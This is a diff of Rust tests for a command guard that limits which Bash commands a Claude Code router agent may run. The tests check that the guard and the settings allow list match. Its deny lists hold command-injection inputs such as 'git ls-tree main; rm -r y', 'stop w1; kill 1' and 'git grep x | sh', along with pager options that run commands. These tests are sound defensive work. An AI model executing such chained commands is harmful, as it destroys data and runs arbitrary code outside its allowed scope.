+        "scripts/router-worker.sh stop ../w1",
+        "scripts/router-worker.sh stop w1; kill 1",
+    ] {
+        assert!(bash(no).is_some(), "guard allowed {no:?}");
+    }
+}
+
+/// A worker's Bash call as Claude Code 2.1.288 delivered it from a `claude --bg --agent worker` session
+/// (E-ROUTER3.W10 probe P2; ids and paths replaced): agent_type is "worker", so the router guard
+/// passes it untouched, and the session's own permission mode travels with it.
+const CAPTURED_BG_WORKER_BASH: &str = r#"{"session_id":"s","transcript_path":"/t.jsonl","cwd":"/w","scratchpad_dir":"/t","prompt_id":"p","permission_mode":"acceptEdits","agent_type":"worker","hook_event_name":"PreToolUse","tool_name":"Bash","tool_input":{"command":"printenv PROBE_MARK","description":"Check PROBE_MARK environment variable"},"tool_use_id":"u1"}"#;
+
+#[test]
+fn router_guard_leaves_a_background_workers_calls_alone() {
+    assert_eq!(guard_event(serde_json::from_str(CAPTURED_BG_WORKER_BASH).unwrap()), None);
+}
+
+/// E-ROUTER3.W10: the settings allow exactly the launcher shapes the guard admits; `wait` and `send`
+/// are gone from both. E-ROUTER3.W8: `worktree add|remove` are in. E-WSANDBOX.W5: `resume <name>`
+/// and `status [<name>]` are in.
+#[test]
+fn settings_allow_exactly_the_launcher_shapes_the_guard_admits() {
+    let modes: Vec<String> = settings()["permissions"]["allow"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .filter_map(|a| a.as_str().unwrap().strip_prefix("Bash(scripts/router-worker.sh ").map(|m| m.trim_end_matches(" *)").trim_end_matches(')').to_string()))
+        .collect();
+    // E-WSANDBOX.W7 C10: prune, bare
+    assert_eq!(modes, ["spawn", "stop", "resume", "status", "status", "prune", "watchdog start", "watchdog stop", "worktree add", "worktree remove"]);
+    assert_eq!(bash("scripts/router-worker.sh prune"), None, "the guard refuses the allowed prune");
+    assert_eq!(bash("scripts/router-worker.sh status"), None, "the guard refuses the allowed bare status");
+    for (m, arg) in [
+        ("resume", "w1"),
+        ("status", "w1"),
+        ("watchdog start", "r1"),
+        ("watchdog stop", "r1"),
+        ("worktree add", "epic/E-X"),
+        ("worktree remove", "wu/E-X/w1-a"),
+    ] {
+        assert_eq!(bash(&format!("scripts/router-worker.sh {m} {arg}")), None, "the guard refuses the allowed {m}");
+    }
+}
+
+/// C1: the router reads more of git in plain words - git grep (at any ref), git ls-tree, git worktree list
+/// and git branch --list - and never git grep's pager option, which runs a command.
+#[test]
+fn router_guard_admits_the_read_only_git_searches() {
+    for ok in [
+        "git grep -n word main -- src",
+        "git grep -n -i -e notes -e refspec main -- scripts/router-gh.sh",
+        "git grep -c W6 origin/epic/E-DOCSPLIT -- docs/work",
+        "git ls-tree --name-only main docs/backlog/",
+        "git ls-tree -r HEAD",
+        "git worktree list",
+        "git worktree list --porcelain",
+        "git branch --list main",
+        "git branch --list main epic/E-X",
+    ] {
+        assert_eq!(bash(ok), None, "guard denied {ok:?}");
+    }
+    for no in [
+        "git grep -O vim x",
+        "git grep -nO vim x",
+        "git grep -Ovim x",
+        "git grep --open-files-in-pager=vim x",
+        "git grep --open-files-in-pager vim x",
+        "git grep --open x",
+        "git grep --o x",
+        "git grep --output=x y",
+        "git worktree add x",
+        "git worktree prune",
+        "git worktree list x",
+        "git branch --list -D main",
+        "git branch --list main -d",
+        "git ls-tree main; rm -r y",
+        "git grep x | sh",
+    ] {
+        assert!(bash(no).is_some(), "guard allowed {no:?}");
+    }
+}
+
+/// C1, C10 and G1: every permissions.allow line of .claude/settings.json is a shape the guard admits, shown on
+/// one example each, and the list holds exactly these lines: router-watch.sh by its five kinds (G1), the
+/// read-only git searches (C1) and the launcher's prune (C10).
+#[test]
+fn settings_allow_only_shapes_the_guard_admits() {
+    let examples: Vec<(&str, &str)> = vec![
+        ("Bash(gh pr list *)", "gh pr list --state open"),
+        ("Bash(gh pr status *)", "gh pr status --json state"),
+        ("Bash(gh pr view *)", "gh pr view 12"),
+        ("Bash(git branch --all -v)", "git branch --all -v"),
+        ("Bash(git branch --all)", "git branch --all"),
+        ("Bash(git branch --list *)", "git branch --list main"),
+        ("Bash(git branch -a -v)", "git branch -a -v"),
+        ("Bash(git branch -a)", "git branch -a"),
+        ("Bash(git branch -av)", "git branch -av"),
+        ("Bash(git branch -v)", "git branch -v"),
+        ("Bash(git branch -va)", "git branch -va"),
+        ("Bash(git branch -vv)", "git branch -vv"),
+        ("Bash(git diff *)", "git diff main"),
+        ("Bash(git grep *)", "git grep -n word main -- src"),
+        ("Bash(git log *)", "git log --oneline -5"),
+        ("Bash(git ls-tree *)", "git ls-tree --name-only main docs"),
+        ("Bash(git show *)", "git show HEAD"),
+        ("Bash(git status *)", "git status --short"),
+        ("Bash(git worktree list --porcelain)", "git worktree list --porcelain"),
+        ("Bash(git worktree list)", "git worktree list"),
+        ("Bash(ps -ef)", "ps -ef"),
+        ("Bash(ps aux)", "ps aux"),
+        ("Bash(scripts/notify-owner.py --check)", "scripts/notify-owner.py --check"),
+        ("Bash(scripts/notify-owner.py --dry-run)", "scripts/notify-owner.py --dry-run"),
+        ("Bash(scripts/notify-owner.py --send)", "scripts/notify-owner.py --send"),
+        ("Bash(scripts/router-app.sh del *)", "scripts/router-app.sh del question/q1"),
+        ("Bash(scripts/router-app.sh stage *)", "scripts/router-app.sh stage E-X.W1 building"),
+        ("Bash(scripts/router-app.sh start *)", "scripts/router-app.sh start r1"),
+        ("Bash(scripts/router-inbox.sh consume *)", "scripts/router-inbox.sh consume abc"),
+        ("Bash(scripts/router-inbox.sh init)", "scripts/router-inbox.sh init"),
+        ("Bash(scripts/router-inbox.sh status)", "scripts/router-inbox.sh status"),
+        ("Bash(scripts/router-inbox.sh watch *)", "scripts/router-inbox.sh watch 60"),
+        ("Bash(scripts/router-watch.sh commit *)", "scripts/router-watch.sh commit abc1234"),
+        ("Bash(scripts/router-watch.sh merged *)", "scripts/router-watch.sh merged wu/E-X/w1-a epic/E-X"),
+        ("Bash(scripts/router-watch.sh pushed *)", "scripts/router-watch.sh pushed epic/E-X"),
+        ("Bash(scripts/router-watch.sh signed *)", "scripts/router-watch.sh signed abc1234"),
+        ("Bash(scripts/router-watch.sh tagged *)", "scripts/router-watch.sh tagged v1.0.0"),
+        ("Bash(scripts/router-worker.sh prune)", "scripts/router-worker.sh prune"),
+        ("Bash(scripts/router-worker.sh resume *)", "scripts/router-worker.sh resume w1"),
+        ("Bash(scripts/router-worker.sh status)", "scripts/router-worker.sh status"),
+        ("Bash(scripts/router-worker.sh status *)", "scripts/router-worker.sh status w1"),
+        ("Bash(scripts/router-worker.sh spawn *)", "scripts/router-worker.sh spawn w1 /Users/o/Keel-x .router/briefs/w1.md opus"),
+        ("Bash(scripts/router-worker.sh stop *)", "scripts/router-worker.sh stop w1"),
+        ("Bash(scripts/router-worker.sh watchdog start *)", "scripts/router-worker.sh watchdog start r1"),
+        ("Bash(scripts/router-worker.sh watchdog stop *)", "scripts/router-worker.sh watchdog stop r1"),
+        ("Bash(scripts/router-worker.sh worktree add *)", "scripts/router-worker.sh worktree add epic/E-X"),
+        ("Bash(scripts/router-worker.sh worktree remove *)", "scripts/router-worker.sh worktree remove wu/E-X/w1-a"),
+    ];
+    let mut allow: Vec<String> = settings()["permissions"]["allow"].as_array().unwrap().iter().map(|a| a.as_str().unwrap().to_string()).collect();
+    allow.sort();
+    let mut want: Vec<String> = examples.iter().map(|(a, _)| a.to_string()).collect();
+    want.sort();
+    assert_eq!(allow, want, "permissions.allow differs from the shapes the guard admits");
+    for (line, ex) in &examples {
+        let inner = line.strip_prefix("Bash(").unwrap().strip_suffix(')').unwrap();
+        match inner.strip_suffix(" *") {
+            Some(prefix) => assert!(ex.starts_with(&format!("{prefix} ")), "{line}: example {ex:?}"),
+            None => assert_eq!(&inner, ex, "{line}"),
+        }
+        assert_eq!(bash(ex), None, "{line}: the guard refuses its example {ex:?}");
+    }
+}
+
+/// C10: the guard admits the launcher's prune, bare.
+#[test]
+fn router_guard_admits_prune_bare() {
+    assert_eq!(bash("scripts/router-worker.sh prune"), None);
+    for no in ["scripts/router-worker.sh prune x", "scripts/router-worker.sh prune --all", "scripts/router-worker.sh prunex"] {
+        assert!(bash(no).is_some(), "guard allowed {no:?}");
+    }
+}
+
+/// E-WSANDBOX.W5 review round 1: the guard's resume and status shapes repeat the launcher's one name
+/// rule (valid_name); this ties the two, so a change to either fails here.
+#[test]
+fn the_guards_worker_name_is_the_launchers_name_rule() {
+    let launcher = std::fs::read_to_string(root().join("scripts/router-worker.sh")).unwrap();
+    let guard = std::fs::read_to_string(root().join("scripts/router-guard.jq")).unwrap();
+    let rule = regex::Regex::new(r"(?m)^name_ok\(\) \{ expr .\$1. : '\^(.+)\$' >/dev/null; \}$").unwrap();
+    let rule = rule.captures(&launcher).expect("the launcher's name_ok rule")[1].replace(r"\{", "{").replace(r"\}", "}");
+    for shape in ["resume ", "status( "] {
+        let at = guard.find(&format!("scripts/router-worker\\\\.sh {shape}")).unwrap_or_else(|| panic!("no {shape} shape in the guard"));
+        let tail = &guard[at + "scripts/router-worker\\\\.sh ".len() + shape.len()..];
+        assert!(tail.starts_with(&rule), "the guard's {shape:?} name is not the launcher's rule {rule:?}: {}", &tail[..60]);
+    }
+}
